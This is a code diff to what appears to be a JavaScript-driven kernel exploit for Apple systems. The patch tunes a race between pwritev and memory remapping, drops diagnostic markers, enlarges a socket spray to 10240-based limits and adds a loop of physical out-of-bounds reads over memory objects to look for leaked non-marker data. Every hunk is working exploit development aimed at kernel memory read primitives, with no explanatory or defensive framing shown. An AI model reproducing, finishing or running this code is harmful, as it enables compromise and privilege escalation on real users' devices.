@@ -1065,18 +1065,32 @@
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
-      if (!wait_race_sync()) {
-        uwrite64(_marker_surface + 0x3F30n, 0x544d4f5554000000n); // "TMOU"
-        uwrite64(target_object_sync_ptr, 0n);
-        return 1n;
+      uwrite64(_marker_surface + 0x3F18n, w); // pwritev return
+      // Poll with timeout (2 seconds)
+      let wait_count = 0n;
+      while (uread64(race_sync_ptr) == 1n) {
+        usleep(1n);
+        wait_count++;
+        if (wait_count > 2000000n) {
+          uwrite64(_marker_surface + 0x3F30n, 0x544d4f5554000000n); // "TMOU"
+          uwrite64(target_object_sync_ptr, 0n);
+          return 1n;
+        }
       }
+      uwrite64(_marker_surface + 0x3F30n, try_idx); // try_idx after sync
       let kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map failed!!!"); exit(0n); }
       if (w == 0xFFFFFFFFFFFFFFFFn) {
-        read_race_succeeded = true;
-        success_read_count += 0x1n;
-        if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
-        break;
+        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+        let marker = uread64(buffer);
+        if (marker != random_marker) {
+          read_race_succeeded = true;
+          success_read_count += 0x1n;
+          if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
+          break;
+        } else {
+          usleep(1n);
+        }
       }
       if (try_idx == 500n) { break; }
     }
@@ -1417,26 +1431,22 @@
       }
       let search_mappings = [];
       for (let s = 0n; s < n_of_search_mappings; s++) {
-        let search_mapping_address = malloc(search_mapping_size);
+        let search_mapping_address = new_bigint();
+        kr = mach_vm_allocate(mach_task_self(), get_bigint_addr(search_mapping_address), search_mapping_size, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR);
+        if (kr != KERN_SUCCESS) {
+          LOG("[-] mach_vm_allocate failed!!!");
+          exit(0n);
+        }
         for (let k = 0n; k < search_mapping_size; k += PAGE_SIZE) {
           uwrite64(search_mapping_address + k, random_marker);
         }
         search_mappings.push(search_mapping_address);
       }
       uwrite64(_marker_surface + 0x3F08n, 0x5056313034000000n); // "PV104\0\0\0"
-      // DIAG: test if socket creation works in MPD
-      let test_sock = spray_socket([], []);
-      uwrite64(_marker_surface + 0x3F20n, test_sock);
-      if (test_sock == 0xFFFFFFFFFFFFFFFFn) {
-        LOG("[-] socket creation FAILED in MPD - sandbox restriction");
-        uwrite64(_marker_surface + 0x3F08n, 0x534f434b46414900n); // "SOCKFAI\0"
-        return; // cannot proceed without sockets
-      }
-      LOG("[+] socket creation OK in MPD");
       socket_ports = [];
       socket_pcb_ids = [];
       socket_ports_count = 0n;
-      const OPEN_MAX = 5120n;
+      const OPEN_MAX = 10240n;
       let maxfiles = 3n * OPEN_MAX;
       let leeway = 4096n * 2n;
       for (let socket_count = 0n; socket_count < maxfiles - leeway; socket_count++) {
@@ -1446,15 +1456,6 @@
           break;
         } else {
           socket_ports_count++;
-        }
-        if (socket_ports_count >= 50n) {
-          LOG("[+] socket spray cap reached: " + socket_ports_count.hex());
-          break;
-        }
-        // DIAG: write progress marker every 50 sockets
-        if (socket_ports_count % 50n == 0n) {
-          uwrite64(_marker_surface + 0x3F08n, 0x5350525900000000n); // "SPRY\0\0\0\0"
-          uwrite64(_marker_surface + 0x3F20n, socket_ports_count);
         }
       }
       let start_pcb_id = socket_pcb_ids[0];
@@ -1480,41 +1481,17 @@
         }
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
-        // DIAG: verify search_mapping is still readable after MO creation
-        let sm_diag = uread64(search_mapping_address);
-        uwrite64(_marker_surface + 0x3F40n, sm_diag); // search_mapping[0] value
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
-        uwrite64(_marker_surface + 0x3F10n, 0x534d4d3100000000n); // "SMM1" — before mach_vm_map
-        // 4. Map MO at a fresh address (avoid overwriting pc_address)
-        let map_size = PAGE_SIZE;
-        let mo_read_addr = new_bigint();
-        kr = mach_vm_map(mach_task_self(), get_bigint_addr(mo_read_addr), map_size, 0n, VM_FLAGS_ANYWHERE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-        uwrite64(_marker_surface + 0x3F10n, 0x534d4d3200000000n + kr); // "SMM2"+kr
-        uwrite64(_marker_surface + 0x3F28n, 0x4d41503100000000n + kr); // "MAP1"+kr
-        if (kr != KERN_SUCCESS) {
-          mach_port_deallocate(mach_task_self(), memory_object);
-          continue;
+        let seeking_offset = 0n;
+        while (seeking_offset < search_mapping_size) {
+          kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
+          if (kr == KERN_SUCCESS) {
+            success = true;
+            break;
+          }
+          seeking_offset += PAGE_SIZE;
         }
-        uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
-        // DIAG: store mo_read_addr for debugging
-        uwrite64(_marker_surface + 0x3F50n, mo_read_addr);
-        // VFS race via free_thread: signal → pwritev → wait → restore → pread
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01"
-        let oob_read_buf = calloc(1n, oob_size);
-        kr = physical_oob_read_mo(memory_object, 0n, oob_size, oob_offset, oob_read_buf);
-        let diag_first_val = uread64(oob_read_buf);
-        free(oob_read_buf);
-        uwrite64(_marker_surface + 0x3F48n, diag_first_val);
-        if (diag_first_val != random_marker) {
-          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K"
-          LOG("[+] VFS race found non-marker data! val=" + diag_first_val.hex());
-          success = true;
-        } else {
-          uwrite64(_marker_surface + 0x3F10n, 0x4d524b3200000000n); // "MRK2"
-        }
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303400000000n); // "DG04"
         // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
-        uwrite64(_marker_surface + 0x3F08n, 0x4445414c00000000n + (s << 40n)); // "DEAL<s>\0\0"
         // Skip mach_port_deallocate too — can hang after VFS race
         if (success == true) {
           break;
